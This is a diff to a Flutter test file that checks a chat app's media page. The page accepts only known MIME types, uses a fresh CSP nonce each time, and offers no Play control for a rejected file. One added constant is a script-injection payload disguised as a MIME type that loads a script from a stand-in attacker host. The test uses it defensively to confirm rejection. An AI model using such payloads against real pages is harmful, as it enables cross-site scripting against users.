@@ -3,6 +3,8 @@ import 'dart:typed_data';
 
 import 'package:flutter/material.dart';
 import 'package:flutter_test/flutter_test.dart';
+import 'package:liquid/src/agent/media_page.dart';
+import 'package:liquid/src/agent/media_tile.dart';
 import 'package:liquid/src/agent/sealed_page.dart';
 import 'package:liquid/src/rust/api/attachments.dart';
 import 'package:liquid/src/rust/api/events.dart';
@@ -30,6 +32,9 @@ BridgeFileAsset _asset(String text) => BridgeFileAsset(
   bytes: utf8.encode(text),
 );
 
+const _crafted =
+    "video/x';</script><script nonce=page src=https://evil.example/a></script>";
+
 void main() {
   late List<String> pages;
 
@@ -47,6 +52,30 @@ void main() {
   String source(String type, String text) =>
       'data:$type;base64,${base64Encode(utf8.encode(text))}';
 
+  test('a media page takes only known types and names its own script by a '
+      'word no file can know', () {
+    String page(String type) => mediaPageDocument(
+      type,
+      utf8.encode('clip'),
+      background: '#000',
+      text: '#fff',
+      dark: true,
+    );
+    expect(() => page(_crafted), throwsArgumentError);
+    expect(playableType('crafted', _crafted), isNull);
+    expect(playableType('recording', 'Video/MP4; codecs=avc1'), 'video/mp4');
+    final nonces = {
+      for (var time = 0; time < 2; time++)
+        RegExp("script-src 'nonce-([^']{22,})'")
+            .firstMatch(page('video/mp4'))![1]!,
+    };
+    expect(nonces, hasLength(2));
+    final one = page('video/mp4');
+    final nonce = RegExp("'nonce-([^']+)'").firstMatch(one)![1]!;
+    expect('<script'.allMatches(one), hasLength(1));
+    expect(one, contains('<script nonce="$nonce">'));
+  });
+
   testWidgets('sound and video of a message load only when played: sound in '
       'its place, video in a dialog', (tester) async {
     final chat = await showChat(
@@ -61,6 +90,7 @@ void main() {
               _file('s', 'memo.mp3', 'audio/mpeg'),
               _file('v', 'recording', 'video/mp4'),
               _file('t', 'notes.txt', 'text/plain'),
+              _file('x', 'crafted', _crafted),
             ],
           ),
           1,
@@ -71,6 +101,7 @@ void main() {
           host.session.media.addAll({'s': _asset('tone'), 'v': _asset('clip')}),
     );
     expectOne(find.bySemanticsLabel('Preview notes.txt'));
+    expectNone(find.bySemanticsLabel('Play crafted'));
     expect(chat.actions.where((call) => call.startsWith('media')), isEmpty);
 
     await tap(tester, find.bySemanticsLabel('Play memo.mp3'));
